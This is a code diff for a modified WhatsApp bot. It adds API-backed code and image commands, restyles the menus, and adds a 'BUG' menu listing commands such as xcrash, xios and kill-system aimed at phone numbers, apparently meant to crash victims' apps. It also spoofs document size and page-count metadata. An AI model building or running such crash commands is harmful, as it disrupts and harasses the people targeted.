+        if (!text) return m.reply(`masukkan nama fiturnya.\n\n*Example*:\n${prefix + command} swgc`)
+        
+        m.reply(mess.wait)
+        try {
+          const res = await axios.get(`https://api-faa.my.id/faa/generatecjs?fitur=${text}`)
+          const data = res.data
+          
+          if (data.status && data.code) {
+            m.reply(`nama fitur: ${data.fitur}\nbahasa program: ${data.language}\ncode:\n${data.code}`);
+        } else {
+            m.reply(`gagal mengambil code.\nResponse: ${JSON.stringify(data)}`);
+          } 
+        }catch (error) {
+          console.error(error);
+          m.reply('⚠️ Terjadi error saat mengambil code dari API.');
+        }
+      }
+			break;
+			
+			
+			case 'iqc': {
+    if (!text) return m.reply(`Masukkan prompt dan baterai!\nFormat: ${prefix + command} prompt | baterai\nContoh: ${prefix + command} hacker cyberpunk | 80`)
+
+    try {
+        m.reply('⏳ Membuat gambar...')
+
+        // Split prompt dan baterai
+        let [prompt, batre] = text.split('|').map(v => v.trim())
+        if (!prompt) return m.reply('Prompt tidak boleh kosong!')
+        if (!batre) batre = 25 // default 25%
+        else if (isNaN(batre) || batre < 0 || batre > 100) batre = 25
+
+        const jam = new Date().toLocaleTimeString('id-ID', { hour: '2-digit', minute: '2-digit' })
+
+        // GET IMAGE AS BUFFER
+        const url = `https://api-faa.my.id/faa/iqcv2?prompt=${encodeURIComponent(prompt)}&jam=${jam}&batre=${batre}`
+        const response = await axios.get(url, { responseType: 'arraybuffer' })
+
+        await naze.sendMessage(m.chat, { 
+            image: Buffer.from(response.data),
+            caption: `Iqc Generated\nText: *${prompt}*\nJam: ${jam}\nBaterai: ${batre}%`
+        }, { quoted: m })
+
+    } catch (e) {
+        console.log(e)
+        m.reply('❌ Terjadi kesalahan saat memproses gambar.')
+    }
+}
+break
+			
+			
+			
+			
+			
+			
+			
+			
+			
 			// Menu
 			case 'menu': {
 				if (args[0] == 'set') {
@@ -3952,7 +7308,7 @@ module.exports = naze = async (naze, m, msg, store) => {
 ├ *Money* : ${db.users[m.sender] ? db.users[m.sender].money.toLocaleString('id-ID') : '0'}
 ╰─┬────❍
 ╭─┴─❍「 *BOT INFO* 」❍
-├ *Nama Bot* : ${db?.set?.[botNumber]?.botname || 'Naze Bot'}
+├ *Nama Bot* : ${db?.set?.[botNumber]?.botname || 'Neo Bot'}
 ├ *Powered* : @${'0@s.whatsapp.net'.split('@')[0]}
 ├ *Owner* : @${ownerNumber[0].split('@')[0]}
 ├ *Mode* : ${naze.public ? 'Public' : 'Self'}
@@ -4099,6 +7455,20 @@ module.exports = naze = async (naze, m, msg, store) => {
 │${setv} ${prefix}nightcore (reply audio)
 │${setv} ${prefix}getexif (reply sticker)
 ╰─┬────❍
+╭─┴❍「 *BUG* 」❍
+│${setv} ${prefix}xcrash 62×××
+│${setv} ${prefix}xdouch 62×××
+│${setv} ${prefix}xtrsah 62×××
+│${setv} ${prefix}xandro 62×××
+│${setv} ${prefix}xios 62×××
+│${setv} ${prefix}xiphone 62×××
+│${setv} ${prefix}xvipbug 62×××
+│${setv} ${prefix}kill-system 62×××
+│${setv} ${prefix}ui-system 62×××
+│${setv} ${prefix}killxblank 62×××
+│${setv} ${prefix}ui-max 62×××
+│${setv} ${prefix}fc-max 62×××
+╰─┬────❍
 ╭─┴❍「 *AI* 」❍
 │${setv} ${prefix}ai (query)
 │${setv} ${prefix}simi (query)
@@ -4206,12 +7576,12 @@ module.exports = naze = async (naze, m, msg, store) => {
 │${setv} >
 │${setv} <
 ╰──────❍`
-				await m.reply({
+				await naze.sendMessage(m.chat, {
 					document: fake.docs,
 					fileName: ucapanWaktu,
 					mimetype: pickRandom(fake.listfakedocs),
-					fileLength: '100000000000000',
-					pageCount: '999',
+					fileLength: '1024000000000000000000000',
+					pageCount: '1024000000000000000000000',
 					caption: menunya,
 					contextInfo: {
 						mentionedJid: [m.sender, '0@s.whatsapp.net', ownerNumber[0] + '@s.whatsapp.net'],
@@ -4223,22 +7593,28 @@ module.exports = naze = async (naze, m, msg, store) => {
 							newsletterName: 'Join For More Info'
 						},
 						externalAdReply: {
-							title: author,
-							body: packname,
+							title: `—${author} 🎧`,
+							body: `what about me?`,
 							showAdAttribution: false,
 							thumbnailUrl: profile,
 							mediaType: 1,
 							previewType: 0,
 							renderLargerThumbnail: true,
 							mediaUrl: my.gh,
-							sourceUrl: my.gh,
+							sourceUrl: "https://t.me/Putra_zu",
 						}
 					}
-				})
+				}, { quoted: fakeMsg })
+				await naze.sendMessage(m.chat, {
+          audio: { url: fake.sound },
+          mimetype: 'audio/mpeg',
+          ptt: false
+        }, { quoted: fakeMsg })
+        
 			}
 			break
 			case 'botmenu': {
-				m.reply(`
+				m.replyC(`
 ╭──❍「 *BOT* 」❍
 │${setv} ${prefix}profile
 │${setv} ${prefix}claim
@@ -4278,7 +7654,7 @@ module.exports = naze = async (naze, m, msg, store) => {
 			}
 			break
 			case 'groupmenu': {
-				m.reply(`
+				m.replyC(`
 ╭──❍「 *GROUP* 」❍
 │${setv} ${prefix}add (62xxx)
 │${setv} ${prefix}kick (@tag/62xxx)
@@ -4304,7 +7680,7 @@ module.exports = naze = async (naze, m, msg, store) => {
 			}
 			break
 			case 'searchmenu': {
-				m.reply(`
+				m.replyC(`
 ╭──❍「 *SEARCH* 」❍
 │${setv} ${prefix}ytsearch (query)
 │${setv} ${prefix}spotify (query)
@@ -4323,7 +7699,7 @@ module.exports = naze = async (naze, m, msg, store) => {
 			}
 			break
 			case 'downloadmenu': {
-				m.reply(`
+				m.replyC(`
 ╭──❍「 *DOWNLOAD* 」❍
 │${setv} ${prefix}ytmp3 (url)
 │${setv} ${prefix}ytmp4 (url)
@@ -4337,7 +7713,7 @@ module.exports = naze = async (naze, m, msg, store) => {
 			}
 			break
 			case 'quotesmenu': {
-				m.reply(`
+				m.replyC(`
 ╭──❍「 *QUOTES* 」❍
 │${setv} ${prefix}motivasi
 │${setv} ${prefix}quotes
@@ -4350,7 +7726,7 @@ module.exports = naze = async (naze, m, msg, store) => {
 			}
 			break
 			case 'toolsmenu': {
-				m.reply(`
+				m.replyC(`
 ╭──❍「 *TOOLS* 」❍
 │${setv} ${prefix}get (url) 🔸️
 │${setv} ${prefix}hd (reply pesan)
@@ -4396,8 +7772,26 @@ module.exports = naze = async (naze, m, msg, store) => {
 ╰──────❍`)
 			}
 			break
+			case 'bugmenu': {
+			  m.replyC(`
+╭──❍「 *BUG* 」❍
+│${setv} ${prefix}xcrash 62×××
+│${setv} ${prefix}xdouch 62×××
+│${setv} ${prefix}xtrsah 62×××
+│${setv} ${prefix}xandro 62×××
+│${setv} ${prefix}xios 62×××
+│${setv} ${prefix}xiphone 62×××
+│${setv} ${prefix}xvipbug 62×××
+│${setv} ${prefix}kill-system 62×××
+│${setv} ${prefix}ui-system 62×××
+│${setv} ${prefix}killxblank 62×××
+│${setv} ${prefix}ui-max 62×××
+│${setv} ${prefix}fc-max 62×××
+╰──────❍`)
+			}
+			break
 			case 'aimenu': {
-				m.reply(`
+				m.replyC(`
 ╭──❍「 *AI* 」❍
 │${setv} ${prefix}ai (query)
 │${setv} ${prefix}simi (query)
@@ -4407,14 +7801,14 @@ module.exports = naze = async (naze, m, msg, store) => {
 			}
 			break
 			case 'randommenu': {
-				m.reply(`
+				m.replyC(`
 ╭──❍「 *RANDOM* 」❍
 │${setv} ${prefix}coffe
 ╰──────❍`)
 			}
 			break
 			case 'stalkermenu': {
-				m.reply(`
+				m.replyC(`
 ╭──❍「 *STALKER* 」❍
 │${setv} ${prefix}wastalk
 │${setv} ${prefix}telestalk
@@ -4434,7 +7828,7 @@ module.exports = naze = async (naze, m, msg, store) => {
 			}
 			break
 			case 'gamemenu': {
-				m.reply(`
+				m.replyC(`
 ╭──❍「 *GAME* 」❍
 │${setv} ${prefix}tictactoe
 │${setv} ${prefix}akinator
@@ -4464,7 +7858,7 @@ module.exports = naze = async (naze, m, msg, store) => {
 			}
 			break
 			case 'funmenu': {
-				m.reply(`
+				m.replyC(`
 ╭──❍「 *FUN* 」❍
 │${setv} ${prefix}coba
 │${setv} ${prefix}dadu
@@ -4489,7 +7883,7 @@ module.exports = naze = async (naze, m, msg, store) => {
 			}
 			break
 			case 'ownermenu': {
-				m.reply(`
+				m.replyC(`
 ╭──❍「 *OWNER* 」❍
 │${setv} ${prefix}bot [set]
 │${setv} ${prefix}setbio
@@ -4576,8 +7970,16 @@ module.exports = naze = async (naze, m, msg, store) => {
 		errorCache[errorKey] = errorCache[errorKey].filter(ts => now - ts < 600000);
 		if (errorCache[errorKey].length >= 3) return;
 		errorCache[errorKey].push(now);
-		m.reply('Error: ' + (e?.name || e?.code || e?.output?.statusCode || e?.status || 'Tidak diketahui') + '\nLog Error Telah dikirim ke Owner\n\n')
-		return naze.sendFromOwner(ownerNumber, `Halo sayang, sepertinya ada yang error nih, jangan lupa diperbaiki ya\n\nVersion : *${require('./package.json').version}*\n\n*Log error:*\n\n` + util.format(e), m, { contextInfo: { isForwarded: true }})
+		m.replyC('Error: ' + (e?.name || e?.code || e?.output?.statusCode || e?.status || 'Tidak diketahui') + '\nLog Error Telah dikirim ke Owner\n\n')
+		return naze.sendFromOwner(ownerNumber, `Halo sayang, sepertinya ada yang error nih, jangan lupa diperbaiki ya\n\nVersion : *${require('./package.json').version}*\n\n*Log error:*\n\n` + util.format(e), m, { contextInfo: { 
+		  isForwarded: true },
+		  externalAdReply: {
+        title: `—${author} 🎧`,
+        body: `what about me?`,
+        thumbnailUrl: global.fake.thumbnailUrl,
+        sourceUrl: "https://t.me/Putra_zu",
+      }
+		})
 	}
 }
 
